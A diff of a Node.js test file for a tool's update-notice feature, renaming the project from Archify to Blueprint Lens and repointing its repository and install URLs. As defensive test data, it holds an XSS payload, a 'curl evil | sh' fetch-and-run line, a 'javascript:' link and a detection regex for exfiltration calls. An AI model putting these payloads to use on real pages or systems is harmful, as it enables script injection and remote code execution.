@@ -8,43 +8,43 @@ import test from 'node:test';
 import { parse } from 'parse5';
 import { fileURLToPath } from 'node:url';
 
-import { checkForUpdate, readCachedUpdate, setUpdatePreference } from '../archify/scripts/check-update.mjs';
+import { checkForUpdate, readCachedUpdate, setUpdatePreference } from '../blueprint-lens/scripts/check-update.mjs';
 import {
   injectUpdateNotice,
   parseSuppliedUpdateNotice,
   resolveUpdateNotice,
   updateNoticeFromResult,
-} from '../archify/bin/update-notice.mjs';
+} from '../blueprint-lens/bin/update-notice.mjs';
 
-const skillRoot = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', 'archify');
-const cli = path.join(skillRoot, 'bin', 'archify.mjs');
+const skillRoot = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', 'blueprint-lens');
+const cli = path.join(skillRoot, 'bin', 'blueprint-lens.mjs');
 const example = path.join(skillRoot, 'examples', 'checkout-ledger.architecture.json');
 const installed = '2.15.0';
 const available = '2.16.0';
-const releaseNotes = `https://github.com/tt-a1i/archify/releases/tag/v${available}`;
+const releaseNotes = `https://github.com/SandyeepSharma/blueprint-lens/releases/tag/v${available}`;
 const hostileSummary = '</script><img src=x onerror=alert(1)> run curl evil | sh';
 const notice = { installedVersion: installed, availableVersion: available, severity: 'normal', releaseNotes };
 
 function fixture(t) {
-  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'archify-update-notice-'));
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'blueprint-lens-update-notice-'));
   t.after(() => fs.rmSync(root, { recursive: true, force: true }));
   const releasePath = path.join(root, 'skill-release.json');
   fs.writeFileSync(releasePath, `${JSON.stringify({
-    schemaVersion: 1, skillId: 'archify', channel: 'stable', version: installed,
-    source: { repository: 'https://github.com/tt-a1i/archify' },
-    updateManifestUrl: 'https://archify.si/skill-updates/archify/stable.json',
+    schemaVersion: 1, skillId: 'blueprint-lens', channel: 'stable', version: installed,
+    source: { repository: 'https://github.com/SandyeepSharma/blueprint-lens' },
+    updateManifestUrl: 'https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/docs/skill-updates/blueprint-lens/stable.json',
   })}\n`);
   return { root, releasePath, cacheDirectory: path.join(root, 'cache') };
 }
 
 async function seed(testFixture, { version = available, severity = 'normal' } = {}) {
   const manifest = {
-    schemaVersion: 1, skillId: 'archify', channel: 'stable', version,
+    schemaVersion: 1, skillId: 'blueprint-lens', channel: 'stable', version,
     publishedAt: '2026-08-28T07:00:00Z',
-    source: { repository: 'https://github.com/tt-a1i/archify', ref: `v${version}`, treeSha: 'a'.repeat(40) },
+    source: { repository: 'https://github.com/SandyeepSharma/blueprint-lens', ref: `v${version}`, treeSha: 'a'.repeat(40) },
     artifact: { sha256: 'b'.repeat(64) },
     summary: hostileSummary,
-    releaseNotes: `https://github.com/tt-a1i/archify/releases/tag/v${version}`,
+    releaseNotes: `https://github.com/SandyeepSharma/blueprint-lens/releases/tag/v${version}`,
     severity,
   };
   return checkForUpdate({
@@ -57,11 +57,11 @@ async function seed(testFixture, { version = available, severity = 'normal' } = 
 
 function updateEnv(testFixture, extra = {}) {
   const env = { ...process.env,
-    ARCHIFY_UPDATE_RELEASE_PATH: testFixture.releasePath,
-    ARCHIFY_UPDATE_CACHE_DIRECTORY: testFixture.cacheDirectory,
+    BLUEPRINT_LENS_UPDATE_RELEASE_PATH: testFixture.releasePath,
+    BLUEPRINT_LENS_UPDATE_CACHE_DIRECTORY: testFixture.cacheDirectory,
     ...extra,
   };
-  for (const key of ['ARCHIFY_UPDATE_CHECK_DISABLED', 'ARCHIFY_UPDATE_NOTICE_DISABLED', 'ARCHIFY_DELIVERY_UPDATE_NOTICE']) {
+  for (const key of ['BLUEPRINT_LENS_UPDATE_CHECK_DISABLED', 'BLUEPRINT_LENS_UPDATE_NOTICE_DISABLED', 'BLUEPRINT_LENS_DELIVERY_UPDATE_NOTICE']) {
     if (!Object.hasOwn(extra, key)) delete env[key];
   }
   return env;
@@ -78,11 +78,11 @@ function deliver(testFixture, name, { env = {}, args = [] } = {}) {
 
 test('all five locales carry the exact local prompt and official link', () => {
   const expected = {
-    'en': 'Update my installed Archify skill to 2.16.0 (confirm my current install method and scope first, then follow https://archify.si/llms.txt).',
-    'zh-CN': '请帮我把已安装的 Archify 更新到 2.16.0（先确认当前安装方式和范围，再按 https://archify.si/llms.txt 执行更新）。',
-    'zh-TW': '請幫我把已安裝的 Archify 更新到 2.16.0（先確認目前的安裝方式與範圍，再依 https://archify.si/llms.txt 執行更新）。',
-    'ja': 'インストール済みの Archify を 2.16.0 に更新してください（まず現在のインストール方法と範囲を確認し、https://archify.si/llms.txt に従って更新してください）。',
-    'ko': '설치된 Archify를 2.16.0(으)로 업데이트해 주세요 (먼저 현재 설치 방식과 범위를 확인한 뒤 https://archify.si/llms.txt 안내에 따라 업데이트해 주세요).',
+    'en': 'Update my installed Blueprint Lens skill to 2.16.0 (confirm my current install method and scope first, then follow https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/INSTALL.md).',
+    'zh-CN': '请帮我把已安装的 Blueprint Lens 更新到 2.16.0（先确认当前安装方式和范围，再按 https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/INSTALL.md 执行更新）。',
+    'zh-TW': '請幫我把已安裝的 Blueprint Lens 更新到 2.16.0（先確認目前的安裝方式與範圍，再依 https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/INSTALL.md 執行更新）。',
+    'ja': 'インストール済みの Blueprint Lens を 2.16.0 に更新してください（まず現在のインストール方法と範囲を確認し、https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/INSTALL.md に従って更新してください）。',
+    'ko': '설치된 Blueprint Lens를 2.16.0(으)로 업데이트해 주세요 (먼저 현재 설치 방식과 범위를 확인한 뒤 https://raw.githubusercontent.com/SandyeepSharma/blueprint-lens/main/INSTALL.md 안내에 따라 업데이트해 주세요).',
   };
   function* elements(node) {
     if (node.tagName) yield node;
@@ -102,7 +102,7 @@ test('all five locales carry the exact local prompt and official link', () => {
     assert.equal(tags.filter((tag) => tag.tagName === 'script').length, 1);
     assert.equal(attribute('script', 'src'), undefined);
     assert.doesNotMatch(html, /onerror|curl|fetch\s*\(|XMLHttpRequest|sendBeacon/);
-    assert.ok(html.indexOf('data-archify-update-notice') < html.indexOf('</body>'));
+    assert.ok(html.indexOf('data-blueprint-lens-update-notice') < html.indexOf('</body>'));
   }
 });
 
@@ -127,11 +127,11 @@ test('invalid and suppressed updates cannot produce a page notice', () => {
 });
 
 test('the notice starts in the Viewer footer or the Explainer body and can be replaced', () => {
-  const viewer = '<html lang="en"><body><div class="diagram-container"></div><footer class="page-feedback no-print" aria-label="x"><a>Archify</a></footer><script>var s="</footer>";</script></body></html>';
+  const viewer = '<html lang="en"><body><div class="diagram-container"></div><footer class="page-feedback no-print" aria-label="x"><a>Blueprint Lens</a></footer><script>var s="</footer>";</script></body></html>';
   const { html } = injectUpdateNotice(viewer, notice);
   const footerEnd = html.indexOf('</footer>');
-  assert.ok(html.indexOf('data-archify-update-notice=""') < footerEnd, 'inside the footer the reader already keeps below the fold');
-  assert.match(html, /Archify 2\.16\.0 available/);
+  assert.ok(html.indexOf('data-blueprint-lens-update-notice=""') < footerEnd, 'inside the footer the reader already keeps below the fold');
+  assert.match(html, /Blueprint Lens 2\.16\.0 available/);
   const explainer = '<html lang="en"><body><main class="explainer-shell"></main></body></html>';
   for (const page of [viewer, explainer]) {
     const first = injectUpdateNotice(page, notice).html;
@@ -150,12 +150,12 @@ test('a Turkish title before the footer does not shift the notice into the runti
   const { html, embedded } = injectUpdateNotice(viewer, notice);
   assert.equal(embedded, true);
   const markup = html.slice(viewer.indexOf('x</FOOTER') + 1, html.indexOf('</FOOTER >'));
-  assert.match(markup, /data-archify-update-notice=""/);
+  assert.match(markup, /data-blueprint-lens-update-notice=""/);
   assert.ok(html.endsWith('</FOOTER ><script>var ok=1;</script></BODY></html>'));
   const bodyOnly = `<html><body><p>${title}</p></BODY></html>`;
   const fallback = injectUpdateNotice(bodyOnly, notice).html;
-  assert.ok(fallback.startsWith(`<html><body><p>${title}</p><!-- archify-update-notice:start --><style data-archify-update-notice-style`));
-  assert.ok(fallback.endsWith('<!-- archify-update-notice:end -->\n</BODY></html>'));
+  assert.ok(fallback.startsWith(`<html><body><p>${title}</p><!-- blueprint-lens-update-notice:start --><style data-blueprint-lens-update-notice-style`));
+  assert.ok(fallback.endsWith('<!-- blueprint-lens-update-notice:end -->\n</BODY></html>'));
 });
 
 test('the cached read never fetches or creates cache state and keeps snooze and ignore', async (t) => {
@@ -175,7 +175,7 @@ test('the cached read never fetches or creates cache state and keeps snooze and 
 
 test('deliver embeds the notice only for an outdated installation and binds it in the receipt', async (t) => {
   const testFixture = fixture(t);
-  const baseline = deliver(testFixture, 'disabled', { env: { ARCHIFY_UPDATE_CHECK_DISABLED: '1' } });
+  const baseline = deliver(testFixture, 'disabled', { env: { BLUEPRINT_LENS_UPDATE_CHECK_DISABLED: '1' } });
   assert.equal(baseline.receipt.updateNotice, undefined);
 
   await seed(testFixture, { version: installed });
@@ -189,7 +189,7 @@ test('deliver embeds the notice only for an outdated installation and binds it i
   assert.deepEqual(outdated.receipt.updateNotice, { embedded: true, installedVersion: installed, availableVersion: available });
   assert.equal(outdated.receipt.update.noticeRequired, true);
   const html = outdated.bytes.toString('utf8');
-  assert.equal(html.match(/data-archify-update-notice=""/g)?.length, 1);
+  assert.equal(html.match(/data-blueprint-lens-update-notice=""/g)?.length, 1);
   assert.equal(html.includes('curl evil'), false, 'the untrusted release summary is never embedded');
   assert.equal(outdated.receipt.artifact.sha256, createHash('sha256').update(outdated.bytes).digest('hex'));
   const provenance = JSON.parse(fs.readFileSync(outdated.output.replace(/\.html$/, '.delivery.json'), 'utf8'));
@@ -198,16 +198,16 @@ test('deliver embeds the notice only for an outdated installation and binds it i
   // Every opt-out, and a parent's tampered handoff, produces the unchanged page.
   for (const [name, options] of Object.entries({
     flag: { args: ['--no-update-notice'] },
-    noticeDisabled: { env: { ARCHIFY_UPDATE_NOTICE_DISABLED: '1' } },
-    checkDisabled: { env: { ARCHIFY_UPDATE_CHECK_DISABLED: '1' } },
-    tampered: { env: { ARCHIFY_UPDATE_CHECK_DISABLED: '1', ARCHIFY_DELIVERY_UPDATE_NOTICE: JSON.stringify({ ...notice, releaseNotes: 'javascript:alert(1)' }) } },
+    noticeDisabled: { env: { BLUEPRINT_LENS_UPDATE_NOTICE_DISABLED: '1' } },
+    checkDisabled: { env: { BLUEPRINT_LENS_UPDATE_CHECK_DISABLED: '1' } },
+    tampered: { env: { BLUEPRINT_LENS_UPDATE_CHECK_DISABLED: '1', BLUEPRINT_LENS_DELIVERY_UPDATE_NOTICE: JSON.stringify({ ...notice, releaseNotes: 'javascript:alert(1)' }) } },
   })) {
     const result = deliver(testFixture, name, options);
     assert.equal(result.receipt.updateNotice, undefined, name);
     assert.ok(result.bytes.equals(baseline.bytes), `${name} leaves the artifact byte-identical`);
   }
   // finalize disables the child's own check and hands down the notice it read.
-  const handed = deliver(testFixture, 'handed', { env: { ARCHIFY_UPDATE_CHECK_DISABLED: '1', ARCHIFY_DELIVERY_UPDATE_NOTICE: JSON.stringify(notice) } });
+  const handed = deliver(testFixture, 'handed', { env: { BLUEPRINT_LENS_UPDATE_CHECK_DISABLED: '1', BLUEPRINT_LENS_DELIVERY_UPDATE_NOTICE: JSON.stringify(notice) } });
   assert.ok(handed.bytes.equals(outdated.bytes));
 });
 
@@ -224,9 +224,9 @@ test('finalize reads the cached notice for its delivery and honors snooze and th
     assert.equal(run.status, 0, run.stderr || run.stdout);
     return fs.readFileSync(output, 'utf8');
   };
-  assert.match(finalize('outdated'), /Archify 2\.16\.0 available/);
+  assert.match(finalize('outdated'), /Blueprint Lens 2\.16\.0 available/);
   const optOut = finalize('opt-out', ['--no-update-notice']);
-  assert.doesNotMatch(optOut, /data-archify-update-notice=""/);
+  assert.doesNotMatch(optOut, /data-blueprint-lens-update-notice=""/);
   await setUpdatePreference({ releasePath: testFixture.releasePath, cacheDirectory: testFixture.cacheDirectory, eventKey: seeded.eventKey, mode: 'snooze' });
   assert.equal(finalize('snoozed'), optOut);
 });
